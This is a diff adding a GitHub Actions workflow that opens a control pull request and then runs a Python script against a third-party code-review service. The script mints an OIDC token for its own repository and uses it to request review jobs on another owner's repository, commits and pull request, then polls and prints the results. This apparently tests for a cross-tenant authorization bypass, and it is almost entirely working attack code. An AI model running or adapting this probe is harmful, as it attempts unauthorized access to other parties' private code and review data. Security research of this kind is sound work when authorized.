@@ -1,0 +1,110 @@
+name: i4838-smuggle3
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: write
+  pull-requests: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 28
+    steps:
+      - name: make-pr
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -e
+          git config --global user.email "i4838@users.noreply.github.com"
+          git config --global user.name "i4838"
+          BR="i4838-ctl-$GITHUB_RUN_ID"
+          D="repo-$GITHUB_RUN_ID"
+          git clone --depth 1 "https://x-access-token:${GH_TOKEN}@github.com/antonyoww/ritual-chain-workshop.git" "$D"
+          cd "$D"
+          git checkout -b "$BR"
+          date -u > "i4838-ctl-$GITHUB_RUN_ID.txt"
+          git add .
+          git commit -m "i4838 control commit $GITHUB_RUN_ID"
+          git push origin "$BR"
+          echo "PR_HEAD_SHA=$(git rev-parse HEAD)" >> "$GITHUB_ENV"
+          gh pr create --repo antonyoww/ritual-chain-workshop --title "i4838 approvability control $GITHUB_RUN_ID" --body "control PR for approvability testing" --base main --head "$BR" >/dev/null
+          PR_NUM=$(gh pr view "$BR" --repo antonyoww/ritual-chain-workshop --json number --jq .number)
+          echo "PR_NUM=$PR_NUM" >> "$GITHUB_ENV"
+          echo "PR_BRANCH=$BR" >> "$GITHUB_ENV"
+      - name: smuggle3
+        env:
+          GITHUB_TOKEN: ${{ github.token }}
+        run: |
+          export ACTIONS_ID_TOKEN_REQUEST_URL ACTIONS_ID_TOKEN_REQUEST_TOKEN
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, time
+          URL='https://actions.macroscope.com/api/v1/github-actions/agent-runs'
+          R='antonyoww/ritual-chain-workshop'
+          PR_NUM=int(os.environ['PR_NUM']); PR_HEAD=os.environ['PR_HEAD_SHA']
+          OIDC=None
+          def mint():
+              global OIDC
+              u=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']+'&audience=macroscope'
+              req=urllib.request.Request(u, headers={'Authorization':'Bearer '+os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN'],'User-Agent':'i4838'})
+              with urllib.request.urlopen(req, timeout=30) as r:
+                  OIDC=json.loads(r.read())['value']
+              t=OIDC.split('.')[1]; t+='='*(-len(t)%4)
+              c=json.loads(base64.urlsafe_b64decode(t))
+              print('OIDC_LEN', len(OIDC), 'REPO', c.get('repository'))
+          mint()
+          GH=os.environ.get('GITHUB_TOKEN')
+          def gh(url):
+              h={'User-Agent':'i4838','Accept':'application/vnd.github+json'}
+              if GH: h['Authorization']='Bearer '+GH
+              with urllib.request.urlopen(urllib.request.Request(url,headers=h),timeout=30) as r:
+                  return json.loads(r.read())
+          main=gh('https://api.github.com/repos/%s/commits/main'%R)['sha']
+          print('PR_NUM',PR_NUM,'PR_HEAD',PR_HEAD,'MAIN',main)
+          SEQ=[0]
+          def post(tag, body, timeout=120):
+              data=json.dumps(body).encode()
+              xreq='i4838c-%s-%d-%d'%(tag,int(time.time()*1000),SEQ[0]); SEQ[0]+=1
+              h={'Authorization':'Bearer '+OIDC,'X-Macroscope-Action-Version':'v1','Content-Type':'application/json','Accept':'application/json','User-Agent':'i4838','X-Request-Id':xreq}
+              req=urllib.request.Request(URL,data=data,headers=h,method='POST')
+              try:
+                  with urllib.request.urlopen(req,timeout=timeout) as r: code=r.status; txt=r.read().decode('utf-8','replace'); hs=dict(r.headers)
+              except urllib.error.HTTPError as e: code=e.code; txt=e.read().decode('utf-8','replace'); hs=dict(e.headers)
+              except Exception as e: code=None; txt='ERR '+str(e); hs={}
+              print('RESULT',tag,'CODE',code,'XREQID',xreq,'BODY',txt[:1500].replace('\n',' '))
+              return code,txt,hs
+          def mk(tag, review, extra=None):
+              b={'repository':R,'review':review,'commit':PR_HEAD,'base':main,'idempotencyDiscriminator':'i4838c-%s-%d-%d'%(tag,int(time.time()*1000),SEQ[0]),'pullRequest':PR_NUM}
+              if extra: b.update(extra)
+              return b
+          created=[]
+          def create(tag, review, extra=None):
+              code,txt,hs=post(tag, mk(tag, review, extra))
+              j={}
+              try: j=json.loads(txt)
+              except Exception: pass
+              rid=j.get('runId'); jt=j.get('jobToken')
+              print('RUNID',tag,'rid',rid,'jt_len',len(jt or ''),'keys',list(j.keys())[:8])
+              if rid and jt: created.append([tag,rid,jt])
+          mint()
+          create('d_appr_own', {'kind':'approvability'})
+          create('d_appr_sel_repo', {'kind':'approvability','repository':'pingdotgg/t3code'})
+          create('d_appr_sel_full', {'kind':'approvability','repository':'pingdotgg/t3code','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'})
+          create('d_appr_sel_commit', {'kind':'approvability','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'})
+          create('d_appr_foreign_pr', {'kind':'approvability','repository':'pingdotgg/t3code','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'}, extra={'pullRequest':46069,'base':'af4208eb0a13422ea57bb58032ba99b6670426d4'})
+          create('d_appr_commit_foreign', {'kind':'approvability','repository':'pingdotgg/t3code'}, extra={'commit':'ba428302e694472ffb5a04b4981882d96a35a8fd','base':'af4208eb0a13422ea57bb58032ba99b6670426d4'})
+          create('d_appr_sel_main_full', {'kind':'approvability','repository':'pingdotgg/t3code','commit':'91ecb47e7f0cfc901deccd3d1dc0ffc7fb265d0a'})
+          for tag,rid,jt in created:
+              end=time.time()+220; n=0
+              while time.time()<end and n<70:
+                  n+=1
+                  req=urllib.request.Request(URL+'/'+rid, headers={'Authorization':'Bearer '+jt,'X-Macroscope-Action-Version':'v1','Accept':'application/json','User-Agent':'i4838','X-Request-Id':'i4838c-poll-%s-%d-%d'%(tag,n,SEQ[0])})
+                  SEQ[0]+=1
+                  try:
+                      with urllib.request.urlopen(req,timeout=30) as r: cc=r.status; bb=r.read().decode('utf-8','replace')
+                  except urllib.error.HTTPError as e: cc=e.code; bb=e.read().decode('utf-8','replace')
+                  except Exception as e: cc=None; bb='ERR '+str(e)
+                  print('STATUS',tag,n,'CODE',cc,'BODY',bb[:4000].replace('\n',' '))
+                  if cc==200 and '"running"' not in bb and 'running' not in bb: break
+                  time.sleep(5)
+          print('DONE')
+          PY
